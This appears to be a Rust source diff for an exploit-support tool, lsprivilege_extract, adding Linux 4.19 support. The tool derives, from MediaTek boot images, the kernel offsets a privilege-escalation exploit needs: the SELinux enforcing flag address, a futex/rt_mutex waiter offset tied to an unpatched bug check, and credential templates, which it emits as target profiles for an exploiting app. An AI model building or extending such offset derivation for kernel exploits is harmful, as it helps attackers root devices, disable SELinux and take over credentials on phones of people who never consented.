@@ -10,7 +10,8 @@ use lsprivilege_extract::boot::{BootImage, MTK_DEFAULT_PHYS_LOAD, MTK_VADDR_BASE
 use lsprivilege_extract::btf::Btf;
 use lsprivilege_extract::derive::{
     PSELECT_ROUTE_NFDS, derive_cred_5x, derive_nf_logger_registration, derive_pselect_layout,
-    ensure_rtmutex_43499_unpatched, multicast_waiter_off, relative_symbols,
+    ensure_rtmutex_43499_unpatched, multicast_geometry_419, multicast_waiter_off,
+    multicast_waiter_off_419, relative_symbols,
 };
 use lsprivilege_extract::error::{ExtractError, Result};
 use lsprivilege_extract::fdt::{recover_kernel_phys_load, recover_kernel_phys_load_from_uefi};
@@ -436,6 +437,13 @@ fn run(cli: &Cli) -> Result<i32> {
     }
 
     let mut symbol_offsets = resolve_symbols(&symbols, base);
+    // Linux 4.19 struct selinux_state starts with `bool disabled;` before
+    // `bool enforcing;`, so the enforcing field is selinux_state + 1.
+    if release.as_deref().is_some_and(|value| value.starts_with("4.19.")) {
+        if let Some(Some(offset)) = symbol_offsets.get_mut("off_selinux_enforcing") {
+            *offset = offset.wrapping_add(1);
+        }
+    }
 
     let mut derived: BTreeMap<String, u64> = BTreeMap::new();
     // Infeasible pselect geometry only rules out the select_stack route; it is
@@ -606,9 +614,9 @@ fn run(cli: &Cli) -> Result<i32> {
             .split('.')
             .next()
             .and_then(|part| part.parse::<u32>().ok());
-        if major != Some(5) && major != Some(6) {
+        if major != Some(4) && major != Some(5) && major != Some(6) {
             return Err(ExtractError::new(format!(
-                "--format conf needs a 5.x/6.x release, got {release_text}"
+                "--format conf needs a 4.x/5.x/6.x release, got {release_text}"
             )));
         }
         // Candidate output: emit everything the image actually yielded and
@@ -649,29 +657,59 @@ fn run(cli: &Cli) -> Result<i32> {
         if route.as_deref() == Some("multicast_waiter") {
             const MCAST_BUFFER_SIZE: u64 = 264;
             const RT_MUTEX_WAITER_PI_TREE_ENTRY: u64 = 0x18;
-            match multicast_waiter_off(
-                &boot.kernel,
-                &rel_symbols,
-                &sorted_offsets,
-                MCAST_BUFFER_SIZE,
-                RT_MUTEX_WAITER_PI_TREE_ENTRY,
-            ) {
-                Ok(geom) => {
-                    eprintln!(
-                        "info: multicast waiter_off derived = 0x{:x} \
-                         (setsockopt depth 0x{:x} - futex depth 0x{:x})",
-                        geom.waiter_off, geom.setsockopt_depth, geom.waiter_depth
-                    );
-                    for entry in geometry.iter_mut() {
-                        if entry.0 == "waiter_off" {
-                            entry.1 = geom.waiter_off as i64;
+            if major == Some(4) {
+                // Linux 4.19: futex_wait_requeue_pi is inlined into do_futex and
+                // the setsockopt chain is __arm64_sys_setsockopt -> udp_setsockopt
+                // -> ip_setsockopt -> do_ip_setsockopt.
+                let derived = multicast_waiter_off_419(
+                    &boot.kernel,
+                    &rel_symbols,
+                    &sorted_offsets,
+                    MCAST_BUFFER_SIZE,
+                );
+                let waiter_off = match &derived {
+                    Ok(geom) => {
+                        eprintln!(
+                            "info: 4.19 multicast waiter_off derived = 0x{:x} \
+                             (setsockopt depth 0x{:x} - futex depth 0x{:x})",
+                            geom.waiter_off, geom.setsockopt_depth, geom.waiter_depth
+                        );
+                        Some(geom.waiter_off)
+                    }
+                    Err(err) => {
+                        eprintln!(
+                            "warning: 4.19 multicast waiter_off derivation failed: {err}; \
+                             waiter_off left null"
+                        );
+                        None
+                    }
+                };
+                geometry = multicast_geometry_419(waiter_off);
+            } else {
+                match multicast_waiter_off(
+                    &boot.kernel,
+                    &rel_symbols,
+                    &sorted_offsets,
+                    MCAST_BUFFER_SIZE,
+                    RT_MUTEX_WAITER_PI_TREE_ENTRY,
+                ) {
+                    Ok(geom) => {
+                        eprintln!(
+                            "info: multicast waiter_off derived = 0x{:x} \
+                             (setsockopt depth 0x{:x} - futex depth 0x{:x})",
+                            geom.waiter_off, geom.setsockopt_depth, geom.waiter_depth
+                        );
+                        for entry in geometry.iter_mut() {
+                            if entry.0 == "waiter_off" {
+                                entry.1 = geom.waiter_off as i64;
+                            }
                         }
                     }
+                    Err(err) => eprintln!(
+                        "warning: static multicast waiter_off derivation failed: {err}; \
+                         keeping the proven 5.x constant"
+                    ),
                 }
-                Err(err) => eprintln!(
-                    "warning: static multicast waiter_off derivation failed: {err}; \
-                     keeping the proven 5.x constant"
-                ),
             }
         }
         match route.as_deref() {
@@ -697,7 +735,13 @@ fn run(cli: &Cli) -> Result<i32> {
             "info: {release_text} profile is an unverified candidate; the app validates fields \
              before any execution"
         );
-        let cred: Vec<(String, String)> = if major == Some(5) {
+        let cred: Vec<(String, String)> = if major == Some(4) {
+            eprintln!(
+                "warning: 4.19 credential template is not derived by the extractor yet; \
+                 cred fields stay null until filled from the target image"
+            );
+            Vec::new()
+        } else if major == Some(5) {
             let derived_cred = btf.as_ref().and_then(|btf| {
                 let init_cred_off = symbol_offsets.get("off_init_cred").copied().flatten()?;
                 let size = btf.size("cred")?;
